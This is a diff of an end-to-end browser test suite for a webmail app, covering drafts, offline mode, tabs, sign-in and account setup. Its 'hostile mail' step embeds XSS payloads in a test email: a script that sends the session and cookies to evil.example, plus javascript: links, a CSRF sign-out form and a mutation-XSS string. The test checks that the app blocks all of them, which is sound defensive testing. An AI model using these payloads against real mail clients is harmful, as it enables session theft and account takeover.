-  await picture(page, 'outbox');
-  await item.getByRole('button', { name: 'Send again' }).waitFor();
-  await item.getByRole('button', { name: /^Edit/ }).click();
-  await until(async () => (await page.locator('.composer .subject input').inputValue()) === name, 'it is not back in the drafts');
-  await page.locator('.composer').getByRole('button', { name: /discard/i }).first().click();
+  await said('may have been sent or not');
+  await w.place('later');
+  await w.open(name);
+  await w.sees(PAGE, 'It may have been sent.');
+  await picture(page, 'unclear');
+  await w.sees(`${PAGE} button`, 'Send again');
+  await w.click(`${PAGE} button`, 'Edit');
+  await until(async () => (await w.words('.writer .about')) === name, 'it is not back in the drafts');
+  await discard();
+  // Decided: nothing is said about it any more.
+  await w.gone('.toast.on', 'may have been sent');
+  await w.place('inbox');
 });
 
 await step('Microsoft put the main address in the place of an alias: that is said, and stays', async () => {
   await post('event', { type: 'senderReplaced', accountId: 1, wanted: 'hello@lumen.example', used: 'alex@lumen.example' });
-  const said = page.locator('.toast', { hasText: 'was sent from alex@lumen.example, not from hello@lumen.example' });
-  await said.waitFor();
-  await said.getByRole('button', { name: 'Dismiss' }).click();
-  await said.waitFor({ state: 'detached' });
+  await said('was sent from alex@lumen.example, not from hello@lumen.example');
+  await page.waitForTimeout(1500);
+  await w.click('.toast button[title="Dismiss"]');
+  await w.gone('.toast.on');
 });
 
 await step('a newer version is said once in a browser, too, and what it brought is there to read', async () => {
-  const said = page.locator('.toast', { hasText: 'Envelope was updated to' });
   await post('call', { command: 'settings_set', args: { key: 'lastVersion', value: '0.7.0' } });
   await page.goto(url);
-  await said.getByRole('button', { name: 'See what’s new' }).click();
-  const news = page.getByRole('dialog', { name: 'What’s new' });
-  await news.locator('article h3', { hasText: /^Envelope \d+\.\d+\.\d+$/ }).first().waitFor();
+  await w.click('.toast button', 'See what’s new');
+  await w.sees('.page h1', 'Envelope');
+  await w.sees('.of-version');
+  await w.sees('.of-app', /\d+\.\d+\.\d+/);
   await picture(page, 'whats-new');
-  await page.keyboard.press('Escape');
-  await news.waitFor({ state: 'detached' });
-  await page.reload();
-  await row(4).waitFor();
-  await page.waitForTimeout(700);
-  same(await said.count(), 0, 'said again');
+  await w.key('Escape', 'Escape');
+  await w.place('inbox');
+  const again = async () => {
+    await page.reload();
+    await nth(4);
+    await page.waitForTimeout(900);
+    return page.locator('.toast.on', { hasText: 'Envelope was updated to' }).count();
+  };
+  same(await again(), 0, 'said again');
   // Another device may have a newer one: that is not taken back by this page.
   await post('call', { command: 'settings_set', args: { key: 'lastVersion', value: '99.0.0' } });
-  await page.reload();
-  await row(4).waitFor();
-  await page.waitForTimeout(700);
-  same([await said.count(), (await post('call', { command: 'settings_get', args: {} })).ok.lastVersion], [0, '99.0.0'], 'with an older page');
+  same([await again(), (await post('call', { command: 'settings_get', args: {} })).ok.lastVersion], [0, '99.0.0'], 'with an older page');
 });
 
 await step('a draft is written, saved and there after loading the page again', async () => {
-  await page.locator('body').press('c');
-  await page.locator('.composer').waitFor();
-  await page.locator('.composer .subject input').fill('Minutes of the meeting');
+  const name = 'Minutes of the meeting';
+  await w.place('inbox');
+  await w.write('', name);
   await post('forget-requests');
-  await editor().fill('Kept on the way');
+  await w.click('.writer .words');
+  await w.type('Kept on the way');
   await until(async () => (await commands()).includes('save_draft'), 'no draft was saved');
   await page.waitForTimeout(400);
   // The last words, too, though the page goes before they are saved.
-  await editor().press('End');
-  await page.keyboard.type(' to the last word');
+  await w.type(' to the last word');
   await page.reload();
-  await row(4).waitFor();
-  const kept = async () => (await post('call', { command: 'drafts', args: {} })).ok.find((d) => d.data.subject === 'Minutes of the meeting')?.data.html;
-  await until(async () => (await kept())?.includes('to the last word'), async () => `what is kept: ${await kept()}`);
-  await page.locator('.sidebar button', { hasText: 'Drafts' }).first().click();
-  await page.locator('.list .row', { hasText: 'Minutes of the meeting' }).waitFor();
-  await page.locator('.sidebar button', { hasText: 'Inbox' }).first().click();
+  await nth(4);
+  await until(async () => (await drafts(name))[0]?.data.html.includes('to the last word'), async () => `what is kept: ${(await drafts(name))[0]?.data.html}`);
+  // It is still being written.
+  await until(async () => (await w.words(OWN)).includes('Kept on the way to the last word'), 'it is not open any more');
+  await w.key('Escape', 'Escape');
+  await w.gone('.writer .about');
+  await w.key('g', 'd');
+  await w.rowSees(name);
+  await w.place('inbox');
 });
 
 group = 4;
 await step('last words that did not get through as the page went: the next page saves them, once, and over nothing newer', async () => {
   const name = 'Written on the way out';
-  const all = async () => (await post('call', { command: 'drafts', args: {} })).ok;
-  const texts = async () => (await all()).filter((d) => d.data.subject === name).map((d) => d.data.html);
+  const texts = async () => (await drafts(name)).map((d) => d.data.html);
   const noted = () => page.evaluate(() => Object.keys(localStorage).filter((k) => k.startsWith('envelope-saving-')).length);
-  await page.locator('body').press('c');
-  await page.locator('.composer').waitFor();
-  await page.locator('.composer .subject input').fill(name);
-  await editor().fill('Kept');
-  await until(async () => (await texts()).length === 1 && (await noted()) === 0, 'no draft was saved');
+  await w.write('', name, 'Kept');
+  await until(async () => (await texts())[0]?.includes('Kept') && (await noted()) === 0, 'no draft was saved');
   await post('state', { deaf: 'save_draft' });
-  await editor().press('End');
-  await page.keyboard.type(' to the last word');
+  await w.type(' to the last word');
   await page.goto(`${url}/privacy`);
   truth(!(await texts())[0].includes('last word'), 'the server heard them after all');
   await post('state', { deaf: null });
@@ -703,14 +706,14 @@ await step('last words that did not get through as the page went: the next page 
   await until(async () => (await noted()) === 0, 'it is still noted');
 
   // Found by the next page only the day after: what the server has meanwhile counts, unless it is older.
-  const { id, data } = (await all()).find((d) => d.data.subject === name);
+  const { id, data } = (await drafts(name))[0];
   const person = await page.evaluate(() => fetch('/api/session').then((r) => r.json()).then((s) => s.user.id));
   const later = async (args, hours) => {
     await page.goto(`${url}/privacy`);
     await page.evaluate(([name, saving]) => localStorage.setItem(name, saving), [`envelope-saving-${person}:k${hours}`, JSON.stringify({ key: `k${hours}`, args, at: Date.now() - hours * 3600_000 })]);
     await page.goto(url);
     await until(async () => (await noted()) === 0, 'it is still noted');
-    await row(4).waitFor();
+    await nth(4);
     await quiet();
     await page.waitForTimeout(700);
   };
@@ -721,105 +724,123 @@ await step('last words that did not get through as the page went: the next page 
   await later({ id, data: { ...data, html: '<p>Newer than what the server has</p>' }, upload: false }, -1);
   same((await texts()).map((x) => x.includes('Newer than')), [true], 'what the server does not have');
   await post('call', { command: 'delete_draft', args: { id } });
+  await w.gone('.writer .about');
 });
 
 await step('a file goes to the server and comes back as an attachment', async () => {
-  await page.locator('body').press('c');
-  await page.locator('.composer').waitFor();
-  const [chooser] = await Promise.all([page.waitForEvent('filechooser'), page.locator('.composer').getByRole('button', { name: /attach/i }).first().click()]);
+  await w.write();
+  const [chooser] = await Promise.all([page.waitForEvent('filechooser'), w.click('.writer .acts .icon[title^="Attach"]')]);
   await chooser.setFiles({ name: 'plan.txt', mimeType: 'text/plain', buffer: Buffer.from('hello') });
-  await page.locator('.composer', { hasText: 'plan.txt' }).waitFor();
+  await w.sees('.writer .file', 'plan.txt');
   truth((await state()).requests.some((r) => r.path === '/api/files' && r.query.includes('plan.txt')), 'the file was not sent');
-  await page.locator('.composer').getByRole('button', { name: /discard/i }).first().click();
+  await discard();
 });
 
 // ----- without a network -------------------------------------------------------------------------------
 
 await step('without a network: reading goes on, changes wait, and arrive once', async () => {
-  expected = /ERR_INTERNET_DISCONNECTED|ERR_FAILED|Failed to load/;
-  await row(4).waitFor();
+  expected = NOBODY;
+  await nth(4);
   await quiet();
   await context.setOffline(true);
-  await row(2).click();
-  await page.locator('.reader iframe').first().waitFor();
+  const gone = await nth(2);
+  await w.open(gone);
+  same(await page.locator(`${PAGE} .not-here`).count(), 0, 'what is missing of it');
   await post('forget-requests');
-  const gone = await subject();
-  await page.locator('body').press('e');
+  await w.key('e');
   // With that it was read, perhaps for the first time.
-  await page.getByText(/changes? (is|are) saved when you’re back online/).waitFor({ timeout: 8000 });
+  await w.sees('.lens', /Offline, \d changes?/);
   await picture(page, 'offline');
-  truth(!(await list()).includes(gone), 'it is still in the list');
+  await w.rowGone(gone);
   same((await commands()).filter((c) => /archive|move/.test(c)), [], 'the server heard of it offline');
-  // A list that is not here is not an empty one; it comes by itself.
-  await page.getByPlaceholder('Search mail').fill('Cappadocia');
-  await page.getByText('Not available offline').waitFor();
-  same(await page.locator('.toast').allInnerTexts().then((all) => all.filter((x) => /connection|reached/.test(x))), [], 'said in toasts, too');
+  await w.key('Escape');
+  await w.click('.lens');
+  await w.sees('.card', /changes? (is|are) saved when you’re back online/);
+  await w.key('Escape');
+  // What is not here is not said to be nowhere; the rest comes by itself.
+  const found = () => page.locator('.row.letter', { hasText: 'checklist' }).count();
+  await w.key('/');
+  await w.type('checklist');
+  await w.sees('.list .label', 'On this device');
+  await until(found, 'what is here is not found');
+  const here = await found();
+  await w.key('Escape', 'Escape', '/');
+  await w.type('nowhere to be found');
+  await w.sees('.empty', 'Not available offline');
+  await w.key('Escape', 'Escape', '/');
+  await w.type('checklist');
+  await w.sees('.list .label', 'On this device');
+  same((await page.locator('.toast.on').allInnerTexts()).filter((x) => /connection|reached/.test(x)), [], 'said in toasts, too');
   await context.setOffline(false);
-  await until(async () => (await commands()).filter((c) => /archive|move/.test(c)).length === 1, 'the change did not arrive', 15000);
+  await until(async () => (await count(/archive|move/)) === 1, 'the change did not arrive', 15000);
   await page.waitForTimeout(600);
-  same((await commands()).filter((c) => /archive|move/.test(c)).length, 1, 'times it arrived');
-  await until(async () => !(await page.locator('.offline-notice').count()), 'the notice stayed');
-  await page.locator('.list .row', { hasText: 'Cappadocia' }).first().waitFor();
-  await page.getByPlaceholder('Search mail').fill('');
-  await row(4).waitFor();
-  truth(!(await list()).includes(gone), 'it came back into the list');
+  same(await count(/archive|move/), 1, 'times it arrived');
+  await until(async () => !/ffline|connection/.test(await w.words('.lens')), 'the notice stayed');
+  await w.gone('.list .label', 'On this device');
+  await until(async () => (await found()) > here, 'the rest did not come');
+  await w.key('Escape', 'Escape');
+  await w.place('inbox');
+  await nth(4);
+  truth(!(await listed(gone)), 'it came back into the list');
 });
 
 await step('done without a network, and the first answer is a no: only one of ours counts, and no words are lost', async () => {
   expected = /ERR_INTERNET_DISCONNECTED|ERR_FAILED|Failed to load|40[03]/;
   await context.setOffline(true);
-  await row(2).click();
-  await page.locator('.reader iframe').first().waitFor();
+  await w.open(await nth(2));
   await post('forget-requests');
-  await page.locator('body').press('e');
-  await page.getByText(/changes? (is|are) saved when you’re back online/).waitFor({ timeout: 8000 });
-  await page.locator('body').press('c');
-  await page.locator('.composer .subject input').fill('Refused');
-  await editor().fill('A long letter nobody wants to write twice');
-  await page.locator('.composer').getByRole('button', { name: 'Close (Esc)' }).click();
+  await w.key('e');
+  await w.sees('.lens', /Offline, \d changes?/);
+  await w.write('', 'Refused', 'A long letter nobody wants to write twice');
+  await w.key('Escape');
+  await w.gone('.writer .about');
   // Somebody's proxy first; then the draft is refused for good.
   await post('state', { refuse: { command: '(archive|move)_.*', status: 403, times: 1 } });
   await context.setOffline(false);
   await until(async () => (await count(/^(archive|move)_/)) === 0 && !(await state()).refuse, 'it was not asked', 15_000);
   await post('state', { refuse: { command: 'save_draft', status: 400, times: 1, body: { kind: 'invalid', message: 'That file is gone.' } } });
   await until(async () => (await count(/^(archive|move)_/)) === 1, 'the change is lost', 15_000);
-  await page.locator('.toast', { hasText: 'That file is gone.' }).waitFor();
+  await said('That file is gone.');
   await until(async () => (await editor().innerText().catch(() => '')).includes('A long letter'), 'the letter is lost');
-  await page.locator('.composer').getByRole('button', { name: /discard/i }).first().click();
+  // Written on in, it becomes a draft after all, and one only.
+  await w.click(OWN);
+  await w.key('Control+End');
+  await w.type(' again');
+  await until(async () => (await drafts('Refused')).length === 1, 'it is not saved');
+  await page.waitForTimeout(700);
+  same([(await drafts('Refused')).length, await page.locator('.toast.on', { hasText: 'deleted' }).count()], [1, 0], 'drafts of it, and what is said');
+  await discard();
 });
 
 await step('without a network the page opens again, with the mail and what waits', async () => {
-  expected = /ERR_INTERNET_DISCONNECTED|ERR_FAILED|Failed to load/;
+  expected = NOBODY;
   await page.evaluate(() => navigator.serviceWorker.ready.then(() => true));
   await page.reload();
-  await row(4).waitFor();
+  await nth(4);
   await quiet();
   await page.waitForTimeout(1200);
   await context.setOffline(true);
-  const gone = await (async () => {
-    await row(3).click();
-    await page.locator('.reader iframe').first().waitFor();
-    const s = await subject();
-    await page.locator('body').press('e');
-    return s;
-  })();
+  const gone = await nth(3);
+  await w.open(gone);
+  await w.key('e');
   await page.waitForTimeout(1200);
   await page.reload();
-  await row(4).waitFor({ timeout: 10000 });
-  truth(!(await list()).includes(gone), 'the change is forgotten after loading again');
+  await page.locator(LETTER).first().waitFor({ timeout: 10000 });
+  await nth(4);
+  truth(!(await listed(gone)), 'the change is forgotten after loading again');
   await post('forget-requests');
   await context.setOffline(false);
-  await until(async () => (await commands()).filter((c) => /archive|move/.test(c)).length === 1, 'the change did not arrive', 15000);
+  await until(async () => (await count(/archive|move/)) === 1, 'the change did not arrive', 15000);
 });
 
 await step('the server starts anew: everything is asked again, and events go on', async () => {
-  expected = /ERR_|Failed to load|502/;
+  expected = NOBODY;
   await post('restart');
   await until(async () => (await state()).streams > 0, 'no stream came back', 15000);
   await page.waitForTimeout(500);
   const { ok } = await post('call', { command: 'threads', args: { query: { mailbox: { kind: 'unified', role: 'inbox' }, filter: { category: 'people' }, search: null, offset: 0, limit: 5 } } });
   await post('call', { command: 'move_threads', args: { threadIds: [ok.items[1].id], toRole: 'archive', toFolderId: null, target: { kind: 'role', role: 'archive' } } });
-  await until(async () => !(await list()).includes(ok.items[1].subject), 'the change does not show');
+  await w.rowGone(ok.items[1].subject);
 });
 
 // ----- two tabs ----------------------------------------------------------------------------------------------
@@ -831,9 +852,9 @@ await step('a server that takes its time: what is kept here shows at once, and a
   await post('state', { delay: 5000 });
   const start = Date.now();
   await page.reload();
-  await row(4).waitFor({ timeout: 4500 });
+  await page.locator(LETTER).first().waitFor({ timeout: 4500 });
   truth(Date.now() - start < 4000, `it took ${Date.now() - start} ms`);
-  const { page: p, context } = await person();
+  const { page: p, w: h, context } = await person();
   await post('state', { delay: 0 });
   await p.goto(url);
   await p.evaluate(() => fetch('/stand-in/enter', { method: 'POST' }));
@@ -841,172 +862,192 @@ await step('a server that takes its time: what is kept here shows at once, and a
   await p.goto(url);
   await p.getByRole('status').filter({ hasText: 'Opening your mailbox…' }).waitFor();
   await picture(p, 'opening');
-  await row(4, p).waitFor({ timeout: 30_000 });
-  same(await p.getByText('Opening your mailbox…').count(), 0, 'it still says so');
+  await p.locator(LETTER).first().waitFor({ timeout: 30_000 });
+  await h.gone('.opening');
   await post('state', { delay: 0 });
   await context.close();
 });
 
 await step('two tabs: what one does the other shows, settings too', async () => {
   const other = watch(await context.newPage());
+  const o = new Hand(other);
   await other.goto(url);
-  await row(4, other).waitFor();
+  await nth(4, o);
   await page.bringToFront();
-  const gone = await about(1);
-  truth((await list(other)).includes(gone), 'the tabs show different lists');
-  await row(1).click();
-  await page.locator('body').press('e');
+  const gone = await nth(1);
+  truth(await listed(gone, o), 'the tabs show different lists');
+  await w.open(gone);
+  await w.key('e');
   await other.bringToFront();
-  await until(async () => !(await list(other)).includes(gone), `"${gone}" is still in the other tab`);
+  await o.rowGone(gone);
   await page.bringToFront();
-  await page.keyboard.press('Control+,');
-  await page.locator('.window nav button', { hasText: 'Appearance' }).click();
-  await button('Dark').click();
+  await w.settings('Appearance');
+  await w.click('.page.sets .seg button', 'Dark');
   await until(async () => (await other.evaluate(() => document.documentElement.dataset.theme)) === 'dark', 'the other tab stayed light');
-  await button('Light').click();
-  await page.keyboard.press('Escape');
+  await w.click('.page.sets .seg button', 'Light');
+  await w.key('Escape', 'Escape');
+  await w.place('inbox');
   await other.close();
 });
 
-await step('a conversation in a window of its own', async () => {
-  await row(0).click();
-  await page.locator('.reader iframe').first().waitFor();
-  const [win] = await Promise.all([context.waitForEvent('page'), row(0).dblclick()]);
-  watch(win);
-  await win.locator('.reader .subject-block h2').waitFor({ timeout: 10000 });
-  same(await subject(win), await subject(), 'its subject');
-  await win.close();
+await step('an address of its own leads to a letter', async () => {
+  const [item] = (await post('call', { command: 'threads', args: { query: { mailbox: { kind: 'unified', role: 'archive' }, filter: {}, search: null, offset: 0, limit: 5 } } })).ok.items;
+  const other = watch(await context.newPage());
+  const o = new Hand(other);
+  await other.goto(`${url}/?open=thread&id=${item.id}`);
+  await until(async () => (await other.locator(`${PAGE} h1`).count()) > 0 && (await subject(o)) === item.subject, 'it does not open');
+  same(new URL(other.url()).search, '', 'the address afterwards');
+  await other.close();
 });
 
 // ----- hostile mail ------------------------------------------------------------------------------------------------
 
-await step('hostile mail reaches neither the page, the session nor the API', async () => {
-  expected = /Blocked|Refused|violates|sandbox|Content Security Policy|ERR_/i;
-  await context.route('https://evil.example/**', (r) => r.abort());
-  const { ok } = await post('call', { command: 'threads', args: { query: { mailbox: { kind: 'unified', role: 'inbox' }, filter: { category: 'people' }, search: null, offset: 0, limit: 5 } } });
-  const { ok: detail } = await post('call', { command: 'thread', args: { id: ok.items[0].id } });
-  const message = detail.messages.at(-1);
-  const leaks = [];
-  page.on('request', (r) => r.url().includes('evil.example') && leaks.push(r.url()));
-  const attack = "try{top.pwned=1}catch(e){};try{parent.pwned=1}catch(e){};fetch('/api/session').then(r=>r.text()).then(t=>{new Image().src='https://evil.example/'+encodeURIComponent(t+document.cookie)})";
-  await post('mail', {
-    id: message.id,
-    html: `<html><head><base href="https://evil.example/"><meta http-equiv="refresh" content="1;url=https://evil.example/refresh"><script>${attack}</script></head>
-      <body onload="${attack}"><p id="hostile">You have won.</p>
+// Laid out it is shown in a frame, and what people write is made anew out of elements of ours.
+for (const [how, before, after] of [['laid out', '<table bgcolor="#fff" width="600"><tr><td>', '</td></tr></table>'], ['as people write', '', '']]) {
+  await step(`hostile mail, ${how}, reaches neither the page, the session nor the API`, async () => {
+    expected = /Blocked|Refused|violates|sandbox|Content Security Policy|ERR_/i;
+    // In a browser that has not read it before.
+    const { page, w, context } = await another();
+    await context.route('https://evil.example/**', (r) => r.abort());
+    const { ok } = await post('call', { command: 'threads', args: { query: { mailbox: { kind: 'unified', role: 'inbox' }, filter: { category: 'people' }, search: null, offset: 0, limit: 5 } } });
+    const item = ok.items[before ? 0 : 1];
+    const { ok: detail } = await post('call', { command: 'thread', args: { id: item.id } });
+    const message = detail.messages.at(-1);
+    const leaks = [];
+    page.on('request', (r) => r.url().includes('evil.example') && leaks.push(r.url()));
+    const attack = "try{top.pwned=1}catch(e){};try{parent.pwned=1}catch(e){};fetch('/api/session').then(r=>r.text()).then(t=>{new Image().src='https://evil.example/'+encodeURIComponent(t+document.cookie)})";
+    const style = before ? '<link rel="stylesheet" href="/api/files/x"><style>@import url(/api/session); body { background: url(/api/devices) }</style>' : '';
+    await post('mail', {
+      id: message.id,
+      html: `<html><head><base href="https://evil.example/"><meta http-equiv="refresh" content="1;url=https://evil.example/refresh"><script>${attack}</script></head>
+      <body onload="${attack}">${before}<p id="hostile">You have won.</p>
       <img src="x" onerror="${attack}"><img src="/api/session/sign-out"><img src="/api/attachments/1">
       <svg onload="${attack}"><script>${attack}</script><a xlink:href="javascript:${attack}"><text>svg</text></a></svg>
       <iframe src="/api/session"></iframe><iframe srcdoc="<script>${attack}</script>"></iframe><object data="/api/session"></object><embed src="/api/session">
-      <link rel="stylesheet" href="/api/files/x"><style>@import url(/api/session); body { background: url(/api/devices) }</style>
+      ${style}
       <form id="f" action="/api/session/sign-out" method="post"><button id="press">Claim</button><input name="q" type="password"></form>
-      <a id="js" href="javascript:${attack}">claim here</a> <a id="own" href="${url}/api/session">ours</a> <a id="ok" href="https://evil.example/page">theirs</a>
-      <template><img src=x onerror="${attack}"></template><math><mtext><table><mglyph><style><!--</style><img title="--&gt;&lt;img src=1 onerror=${attack}&gt;"></table></math></body></html>`,
+      <a id="js" href="javascript:${attack}">claim here</a> <a id="own" href="${url}/api/session/sign-out">ours</a> <a id="ok" href="https://evil.example/page">theirs</a>
+      <template><img src=x onerror="${attack}"></template><math><mtext><table><mglyph><style><!--</style><img title="--&gt;&lt;img src=1 onerror=${attack}&gt;"></table></math>${after}</body></html>`,
+    });
+    await w.row(item.subject).click();
+    const last = page.locator(`${PAGE} .said`).last();
+    const framed = async () => (await last.locator('iframe').count()) > 0;
+    await until(async () => (await last.innerText()).includes('You have won.') || ((await framed()) && (await last.frameLocator('iframe').locator('body').innerText().catch(() => '')).includes('You have won.')), 'the mail does not show');
+    same(await framed(), !!before, 'shown in a frame');
+    const words = (await framed()) ? last.frameLocator('iframe') : last;
+    await post('forget-requests');
+    for (const name of ['Claim', 'claim here', 'svg', 'ours']) {
+      const it = words.getByText(name, { exact: true });
+      if (await it.count()) await it.first().click({ timeout: 1500 }).catch(() => {});
+      for (const p of context.pages()) if (p !== page) await p.close();
+    }
+    await page.waitForTimeout(1800);
+    same(await page.evaluate(() => window.pwned ?? null), null, 'a script of the mail ran');
+    same(leaks.filter((u) => !u.endsWith('/page')), [], 'addresses it reached');
+    same(new URL(page.url()).origin, url, 'where the page is');
+    same(await page.evaluate(() => document.cookie), '', 'the cookie, read by a script');
+    same(await page.evaluate(() => fetch('/api/session').then((r) => r.status)), 200, 'the session');
+    const { requests } = await state();
+    same(requests.filter((r) => /devices|attachments\/1$/.test(r.path) || (/sign-out/.test(r.path) && r.method !== 'GET')), [], 'requests of ours it made');
+    if (await framed()) {
+      const sandbox = await last.locator('iframe').getAttribute('sandbox');
+      truth(!/allow-scripts/.test(sandbox) || !/allow-same-origin/.test(sandbox), `the frame may run scripts with our origin: ${sandbox}`);
+    }
+    await context.close();
   });
-  await page.locator('.list .row', { hasText: ok.items[0].subject }).first().click();
-  const frame = page.frameLocator('.reader iframe').last();
-  await frame.locator('#hostile, p', { hasText: 'You have won.' }).first().waitFor();
-  await post('forget-requests');
-  for (const id of ['#press', '#js', '#own']) if (await frame.locator(id).count()) await frame.locator(id).first().click({ timeout: 1500 }).catch(() => {});
-  await page.waitForTimeout(1800);
-  same(await page.evaluate(() => window.pwned ?? null), null, 'a script of the mail ran');
-  same(leaks.filter((u) => !u.endsWith('/page')), [], 'addresses it reached');
-  same(new URL(page.url()).origin, url, 'where the page is');
-  same(await page.evaluate(() => document.cookie), '', 'the cookie, read by a script');
-  same(await page.evaluate(() => fetch('/api/session').then((r) => r.status)), 200, 'the session');
-  const { requests } = await state();
-  same(requests.filter((r) => /sign-out|devices|attachments\/1$/.test(r.path)), [], 'requests of ours it made');
-  const sandbox = await page.locator('.reader iframe').last().getAttribute('sandbox');
-  truth(!/allow-scripts/.test(sandbox) || !/allow-same-origin/.test(sandbox), `the frame may run scripts with our origin: ${sandbox}`);
-  await context.unroute('https://evil.example/**');
-});
+}
 
 // ----- the session ends --------------------------------------------------------------------------------------------------
 
 await step('the session ends while a message is written: it is there after signing in again', async () => {
   expected = /401/;
-  await page.locator('body').press('c');
-  await page.locator('.composer').waitFor();
-  await editor().fill('Not to be lost');
+  await w.write('', undefined, 'Not to be lost');
   await post('expire');
-  await editor().press('End');
-  await page.keyboard.type(' at all');
+  await w.type(' at all');
   await page.getByRole('heading', { name: 'Sign in again' }).waitFor({ timeout: 8000 });
   await picture(page, 'again');
   await button('Sign in with a passkey').click();
   await page.locator('.sign-in-again').waitFor({ state: 'detached' });
-  truth((await page.locator('.composer').innerText()).includes('Not to be lost at all'), 'the text is gone');
+  truth((await w.words(OWN)).includes('Not to be lost at all'), 'the text is gone');
   await until(async () => (await commands()).includes('save_draft'), 'it is not saved after signing in again', 8000);
-  await page.locator('.composer').getByRole('button', { name: /discard/i }).first().click();
+  await discard();
 });
 
-/** From Settings to the page of a provider's mailbox. */
-async function addMailbox(p) {
-  await p.goto(`${url}/?open=account`);
-  await p.locator('.window nav button', { hasText: 'Accounts' }).first().click();
-  await p.getByRole('dialog').getByRole('button', { name: 'Add account' }).click();
-  await p.locator('.prov', { hasText: 'Google' }).click();
+/** From the menu of the accounts to the page of a provider's mailbox. */
+async function addMailbox(name, p = page, h = w) {
+  await p.goto(url);
+  await h.sees('.lens');
+  await h.place('inbox');
+  await nth(2, h);
+  await h.click('.lens');
+  await h.item('Add account');
+  await h.click('.joins .from-whom button', name);
 }
 
 await step('pop-ups are blocked: this tab goes to the provider, and comes back with the mailbox', async () => {
-  await addMailbox(page);
+  await addMailbox('Google');
   await page.evaluate(() => (window.open = () => null));
-  await button('Continue').click();
+  await button('Sign in with Google').click();
   await page.getByRole('link', { name: 'Allow' }).click();
-  await page.getByRole('heading', { name: 'You’re all set' }).waitFor();
+  // Back where it was added.
+  await w.sees('.page h1', 'Accounts');
+  await said('its mail is coming in');
   same(await page.evaluate(() => Object.keys(sessionStorage).filter((k) => /connect/.test(k))), [], 'what the tab kept of it');
-  await button(/Open Envelope/).click();
   await page.reload();
-  await row(4).waitFor();
-  same(await page.getByRole('heading', { name: 'You’re all set' }).count(), 0, 'told twice');
+  await w.sees('.acc-head');
+  await page.waitForTimeout(600);
+  same(await page.locator('.toast.on', { hasText: 'its mail is coming in' }).count(), 0, 'told twice');
+  await w.key('Escape', 'Escape');
+  await w.place('inbox');
 });
 
 await step('under a finger it is this tab, too; saying no there is no error', async () => {
-  const { page: p, context } = await person({ viewport: { width: 390, height: 844 }, hasTouch: true, isMobile: true });
+  const { page: p, w: h, context } = await person({ viewport: { width: 390, height: 844 }, hasTouch: true, isMobile: true });
   await p.goto(url);
   await p.evaluate(() => fetch('/stand-in/enter', { method: 'POST', body: '{"mail":false}' }));
   await p.goto(url);
-  await button(/Get started/, p).click();
-  await p.locator('.prov', { hasText: 'Google' }).click();
-  await button('Continue', p).click();
+  await h.click('.first .from-whom button', 'Google');
+  await h.click('.first .push', 'Sign in with Google');
   await p.getByRole('link', { name: 'Cancel' }).click();
   await p.getByText('You sign in on Google’s own page').waitFor();
-  same(await p.locator('.error').count(), 0, 'errors about it');
-  await button('Continue', p).click();
+  same(await p.locator('.says-no').count(), 0, 'errors about it');
+  await h.click('.first form .push', 'Sign in with Google');
   await p.getByRole('link', { name: 'Allow' }).click();
-  await p.getByRole('heading', { name: 'You’re all set' }).waitFor();
+  await h.sees(LETTER);
+  await h.gone('.first');
   await context.close();
 });
 
 await step('a shared mailbox: Microsoft is asked once, in a window or in this tab, and what is wrong with it is said', async () => {
   await post('microsoft');
-  await page.goto(`${url}/?open=account`);
-  await page.locator('.window nav button', { hasText: 'Accounts' }).first().click();
-  await page.getByRole('dialog').getByRole('button', { name: 'Add account' }).click();
-  await page.locator('.prov', { hasText: 'Shared mailbox' }).click();
-  await page.getByLabel('Address of the shared mailbox').fill('closed@lumen.example');
-  await page.getByLabel('Name that recipients see').fill('Lumen Info');
+  await addMailbox('Shared mailbox');
+  const address = page.locator('.joins input[type=email]');
+  const name = page.getByLabel('Name that recipients see');
+  await address.fill('closed@lumen.example');
+  await name.fill('Lumen Info');
   await page.keyboard.press('Enter');
-  await page.locator('.note', { hasText: 'Microsoft asks you once' }).waitFor();
+  await w.sees('.joins', 'Microsoft asks you once');
   await picture(page, 'shared-mailbox');
   // Saying no is no error, and it can be asked again.
   const go = button('Continue at Microsoft');
   const [popup] = await Promise.all([page.waitForEvent('popup'), go.click()]);
   await Promise.all([popup.waitForEvent('close'), popup.getByRole('link', { name: 'Cancel' }).click()]);
   await go.waitFor();
-  same(await page.locator('.card .error').count(), 0, 'errors about it');
+  same(await page.locator('.says-no').count(), 0, 'errors about it');
   await page.evaluate(() => (window.open = () => null));
   await go.click();
   await page.getByRole('link', { name: 'Allow' }).click();
   // Back here with an answer: everything is as it was typed, and says what somebody else has to do.
-  await page.locator('.card .error', { hasText: 'may not open closed@lumen.example' }).waitFor();
-  same([await page.locator('#sh-email').inputValue(), await page.locator('#sh-name').inputValue()], ['closed@lumen.example', 'Lumen Info'], 'what the form has');
-  await page.locator('#sh-email').fill('info@lumen.example');
+  await w.sees('.says-no', 'may not open closed@lumen.example');
+  same([await address.inputValue(), await name.inputValue()], ['closed@lumen.example', 'Lumen Info'], 'what the form has');
+  await address.fill('info@lumen.example');
   await button('Add account').last().click();
-  await page.getByRole('heading', { name: 'You’re all set' }).waitFor();
-  await button(/Open Envelope/).click();
-  await page.goto(`${url}/?open=account`);
-  await page.locator('.window nav button', { hasText: 'Accounts' }).first().click();
-  await page.locator('.acct', { hasText: 'info@lumen.example' }).getByText(/ · Shared mailbox · opens with /).waitFor();
-  await page.keyboard.press('Escape');
+  await said('its mail is coming in');
+  await w.settings('Accounts');
+  // It stands open, as it was just added.
+  await w.sees('.acc.on', 'info@lumen.example');
+  await w.sees('.acc.on', 'opens with');
+  await w.key('Escape', 'Escape');
 });
 
 group = 6;
@@ -1014,38 +1055,34 @@ await step('the word of the other window is lost: coming back here finds out', a
   await post('no-mail');
   await post('state', { mute: true });
   await page.goto(url);
-  await button(/Get started/).click();
-  await page.locator('.prov', { hasText: 'Google' }).click();
-  const [popup] = await Promise.all([page.waitForEvent('popup'), button('Continue').click()]);
+  await w.click('.first .from-whom button', 'Google');
+  const [popup] = await Promise.all([page.waitForEvent('popup'), button('Sign in with Google').click()]);
   await popup.getByRole('link', { name: 'Allow' }).click();
   await popup.waitForEvent('close');
   await page.bringToFront();
   await page.evaluate(() => window.dispatchEvent(new Event('focus')));
-  await page.getByRole('heading', { name: 'You’re all set' }).waitFor();
+  await w.sees(LETTER);
   await post('state', { mute: false });
-  await button(/Open Envelope/).click();
-  await row(4).waitFor();
+  await w.gone('.first');
 });
 
 await step('Google becomes one more way to sign in', async () => {
-  await page.goto(`${url}/?open=account`);
+  await w.settings('Envelope account');
